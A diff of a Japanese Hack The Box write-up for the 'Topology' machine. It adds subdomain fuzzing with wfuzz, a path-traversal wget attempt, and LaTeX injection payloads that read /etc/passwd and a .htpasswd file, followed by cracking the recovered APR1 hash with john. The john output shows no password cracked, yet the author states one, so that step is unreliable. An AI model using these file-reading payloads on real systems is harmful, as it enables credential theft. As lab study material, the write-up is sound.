@@ -87,19 +87,25 @@ http://latex.topology.htb/equation.php
 サブドメインにlatexが付いているので、/etc/hostsに追加する。
 
 
+## Enumulation
+
 
 ### サブドメイン探索
 
 サブドメインがありそうなので、調べてみる。
-stats.topology.htb を見つけた。
 
+dev.topology.htb, stats.topology.htb を見つけた。
 
 ```
 ┌──(kali㉿kali)-[~/htb/topology]
 └─$ sudo wfuzz -w /home/kali/SecLists/Discovery/DNS/subdomains-top1million-110000.txt -c -f wfuzz-output.txt -u "topology.htb" -H "HOST:FUZZ.topology.htb" --hc 301 --hh 6767  
 
-000000061:   200        5 L      9 W        108 Ch      "stats - stats" 
+=====================================================================
+ID           Response   Lines    Word       Chars       Payload                                                                                                                                           
+=====================================================================
 
+000000019:   401        14 L     54 W       463 Ch      "dev - dev"    
+000000061:   200        5 L      9 W        108 Ch      "stats - stats" 
 ```
 
 画像が貼ってあるサイトだった。
@@ -118,9 +124,9 @@ wget http://stats.topology.htb/files/../etc/passwd
 
 ```
 
-## Enumulation
+### ファイル探索
 
-いくつか見つかったが、アクセスできず。
+いくつか見つかったが、アクセス権限がなかったり、目ぼしいものは見つからず。
 
 ```text
 ┌──(kali㉿kali)-[~/htb/topology]
@@ -134,8 +140,9 @@ wget http://stats.topology.htb/files/../etc/passwd
 /javascript           (Status: 301) [Size: 329] [--> http://stats.topology.htb/javascript/]
 ```
 
+## Foothold
 
-## Latex injection
+### Latex injection
 
 https://gitlab.com/pentest-tools/PayloadsAllTheThings/-/tree/master/LaTeX%20Injection
 
@@ -150,10 +157,44 @@ $\lstinputlisting{/etc/passwd}$
 
 vdaisley というアカウントがあることがわかった。
 
+statsサブドメイン、devサブドメインがあること、
+gobusterで.htpasswdがあることを元に、下記を試すとvdaisleyのパスワードハッシュが見れた。
 
+```
+$\lstinputlisting{/var/www/dev/.htpasswd}$
 
+vdaisley:$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0
+```
 
+上記パスワードハッシュはAPR1-MD5とのこと。
+```
+The string is typically in the format: `$apr1$salt$hashed_password`
 
+- `$apr1$`: This indicates the use of the APR1-MD5 hashing algorithm.
+- `salt`: The salt value used for hashing.
+- `hashed_password`: The result of hashing the password and salt.
+```
+
+john the ripperでハッシュフォーマットを調べてみると、"md5crypt"とのこと。
+```
+┌──(kali㉿kali)-[~/htb/topology]
+└─$ cat id.txt   
+vdaisley:$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0
+
+┌──(kali㉿kali)-[~/htb/topology]
+└─$ john --show=formats id.txt  
+[{"lineNo":1,"login":"vdaisley","ciphertext":"$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0","rowFormats":[{"label":"md5crypt","prepareEqCiphertext":true,"canonHash":["$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0"]},{"label":"md5crypt-long","prepareEqCiphertext":true,"canonHash":["$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0"]}]}]
+
+┌──(kali㉿kali)-[~/htb/topology]
+└─$ john id.txt --wordlist=~/SecLists/Passwords/Leaked-Databases/rockyou-75.txt  --format=md5crypt  
+Using default input encoding: UTF-8
+Loaded 1 password hash (md5crypt, crypt(3) $1$ (and variants) [MD5 256/256 AVX2 8x3])
+Press 'q' or Ctrl-C to abort, almost any other key for status
+0g 0:00:00:00 DONE (2023-08-14 04:35) 0g/s 86994p/s 86994c/s 86994C/s 19591959..171183
+Session completed. 
+```
+
+vdaisley　19591959　とのこと。
 
 
 
